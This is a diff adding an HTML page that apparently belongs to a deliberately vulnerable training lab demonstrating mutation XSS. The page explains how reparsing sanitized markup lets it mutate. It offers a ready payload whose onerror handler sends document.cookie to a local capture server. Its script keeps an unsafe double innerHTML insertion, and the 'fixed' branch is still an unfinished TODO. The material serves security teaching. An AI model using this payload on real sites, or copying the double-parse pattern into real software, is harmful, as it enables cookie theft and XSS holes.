@@ -1,0 +1,77 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Mutation XSS &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>Mutation XSS (#13)</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <p class="muted">
+        This demo "sanitizes" by running your text through
+        <code>document.createElement('div').innerHTML = text</code> once (stage 1), the way
+        a lot of real sanitizers work internally. It then takes that element's
+        <code>.innerHTML</code> back out as a string and inserts it a SECOND time, into a
+        "quote this review" preview box (stage 2) &mdash; a very common pattern (preview,
+        then post). The browser's own HTML parser can rewrite markup differently between
+        those two parses. That rewrite is the mutation.
+      </p>
+      <p class="muted">Try pasting this payload exactly:</p>
+      <pre style="background:#eee; padding:8px; overflow-x:auto;">&lt;svg&gt;&lt;style&gt;&lt;style/&gt;&lt;img src=x onerror="fetch('http://localhost:4000/capture?attack=mxss&amp;cookie='+document.cookie)"&gt;&lt;/svg&gt;</pre>
+      <textarea id="input" rows="2"></textarea>
+      <button id="run">Sanitize, then quote</button>
+    </div>
+    <div class="box">
+      <h3>Stage 1 (sanitized once)</h3>
+      <div id="stage1" style="border:1px dashed #999; padding:8px; min-height:20px;"></div>
+      <p class="muted" id="stage1-src"></p>
+      <h3>Stage 2 (re-parsed a second time, in the "quote this review" box)</h3>
+      <div id="stage2" style="border:1px dashed #999; padding:8px; min-height:20px;"></div>
+    </div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    // A real sanitizer would strip <script>, on*, javascript: etc. This toy
+    // one just lower-cases a naive blacklist pass and otherwise passes
+    // markup through -- real sanitizers can have the same class of bug:
+    // they judge the FIRST parse, not what the SECOND parse produces.
+    function toySanitize(html) {
+      var el = document.createElement('div');
+      el.innerHTML = html;
+      return el.innerHTML;
+    }
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">mxss: ' + (isVulnerable('mxss') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $('#run').on('click', function () {
+        var raw = $('#input').val();
+        var sanitizedOnce = toySanitize(raw);
+        $('#stage1-src').text('Sanitized output (as a string): ' + sanitizedOnce);
+        $('#stage1')[0].innerHTML = sanitizedOnce;
+
+        var vulnerable = isVulnerable('mxss');
+        if (vulnerable) {
+          // VULNERABLE: we trust the already-sanitized string and reparse it
+          // a second time elsewhere in the app. The browser can mutate it
+          // into something executable between the two parses.
+          $('#stage2')[0].innerHTML = sanitizedOnce;
+        } else {
+          // TODO(you): fix for Mutation XSS (#13). Re-sanitize immediately
+          // before EVERY insertion point, not just the first one -- or avoid
+          // the round-trip entirely by keeping the original user text (not
+          // a re-serialized DOM string) as the source of truth. For now
+          // this still does the unsafe double-parse.
+          $('#stage2')[0].innerHTML = sanitizedOnce;
+        }
+      });
+    });
+  </script>
+</body>
+</html>
